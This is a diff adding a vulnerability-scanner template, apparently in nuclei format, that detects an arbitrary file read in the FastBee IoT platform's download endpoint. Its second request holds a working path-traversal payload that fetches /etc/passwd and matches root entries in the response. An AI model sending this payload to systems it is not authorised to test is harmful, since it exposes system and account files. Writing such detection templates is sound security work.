@@ -1,0 +1,48 @@
+id: fastbee-arbitrary-file-read
+name: FastBee - Local File Inclusion
+author: s4e-io
+severity: high
+description: Arbitrary file read vulnerability exists in FastBee IoT platform download, which may lead to sensitive information leakage, data theft and other security risks, thus causing serious harm to the system and users.
+tags:
+- fastbee
+- iot
+- lfi
+- vuln
+- nuclei
+references:
+- https://blog.csdn.net/weixin_43167326/article/details/141806542
+info:
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- raw:
+  - 'GET /prod-api/iot/tool/download?fileName=/../../../../../../../../../etc/passwd HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:[x*]:0:0:)
+  - type: dsl
+    dsl:
+    - contains(content_type, "application/octet-stream")
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    condition: and
+    dsl:
+    - (contains(body_1, "<title>FastBee") && (status_code_1 == 200))
